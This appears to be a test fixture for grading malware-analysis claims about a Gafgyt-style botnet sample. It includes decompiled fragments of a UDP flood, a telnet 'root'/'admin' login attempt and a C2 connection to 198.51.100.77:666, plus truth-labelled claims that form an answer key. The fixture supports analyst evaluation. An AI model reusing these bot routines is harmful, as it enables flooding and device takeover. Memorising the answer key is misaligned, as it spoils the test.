@@ -1,0 +1,32 @@
+{
+ "name": "Gafgyt-style x86 bot, no YARA match",
+ "about": "Self-labelled strings only: family claims must stay speculative without YARA or MalwareBazaar; floods and telnet scanning are shown by code.",
+ "sample": {"kind": "elf", "names": ["x86"], "families": ["Gafgyt / Bashlite-style botnet"], "yara": {"matches": []},
+   "malwarebazaar": {"status": "not_found"}},
+ "ghidra": {
+   "functions": [
+     {"name": "processCmd", "address": "08049a00", "size": 900, "score": 14, "why": ["compares command strings"]},
+     {"name": "sendUDP", "address": "0804a400", "size": 300, "score": 9, "why": ["calls sendto"]},
+     {"name": "StartTheLelz", "address": "0804b000", "size": 700, "score": 12, "why": ["calls connect"]},
+     {"name": "initConnection", "address": "0804c000", "size": 200, "score": 7, "why": ["calls connect"]}],
+   "strings": [
+     {"address": "08050000", "value": "KILLATTK", "used_by": ["processCmd"]},
+     {"address": "08050010", "value": "UDP", "used_by": ["processCmd"]},
+     {"address": "08050020", "value": "LOLNOGTFO", "used_by": ["processCmd"]},
+     {"address": "08050040", "value": "root", "used_by": ["StartTheLelz"]},
+     {"address": "08050048", "value": "admin", "used_by": ["StartTheLelz"]},
+     {"address": "08050060", "value": "198.51.100.77:666", "used_by": ["initConnection"]}],
+   "decompiled": [
+     {"name": "sendUDP", "address": "0804a400", "c": "void sendUDP(uint ip, int port, int secs) {\n  fd = socket(2,2,0);\n  while (time(0) < end) sendto(fd,buf,size,0,&sa,0x10);\n}"},
+     {"name": "StartTheLelz", "address": "0804b000", "c": "void StartTheLelz(void) {\n  fd = socket(2,1,0);\n  sa.sin_port = htons(23);\n  connect(fd,&sa,0x10);\n  send(fd,\"root\\r\\n\",6,0);\n}"},
+     {"name": "initConnection", "address": "0804c000", "c": "int initConnection(void) {\n  fd = socket(2,1,0);\n  sa.sin_port = htons(666);\n  return connect(fd,&sa,0x10);\n}"}]},
+ "claims": [
+   {"truth": true, "text": "It is a Gafgyt (Bashlite) bot.", "kind": "family", "confidence": "confirmed", "family": "Gafgyt", "evidence": ["0x08050020"], "expect": "speculative"},
+   {"truth": true, "text": "It floods targets with UDP packets using sendto.", "kind": "capability", "confidence": "confirmed", "evidence": ["0x0804a400"]},
+   {"truth": true, "text": "It scans for telnet logins and tries root and admin.", "kind": "propagation", "confidence": "likely", "evidence": ["0x0804b000", "0x08050040", "0x08050048"]},
+   {"truth": true, "text": "It connects to its C2 at 198.51.100.77 on port 666.", "kind": "c2", "confidence": "confirmed", "evidence": ["0x0804c000", "0x08050060"]},
+   {"truth": false, "why": "no cipher or ransom note", "text": "It encrypts files on the device and demands a ransom.", "kind": "capability", "confidence": "likely", "evidence": ["0x08049a00"]},
+   {"truth": false, "why": "no keyboard access", "text": "It logs keystrokes.", "kind": "capability", "confidence": "likely", "evidence": ["0x08049a00"]},
+   {"truth": false, "why": "port 4444 never appears", "text": "It opens a backdoor on port 4444.", "kind": "network", "confidence": "confirmed", "evidence": ["0x0804c000"]},
+   {"truth": false, "why": "static only; nothing observed", "text": "It was observed attacking 203.0.113.9.", "kind": "network", "confidence": "confirmed", "evidence": ["0x0804a400"]}]
+}
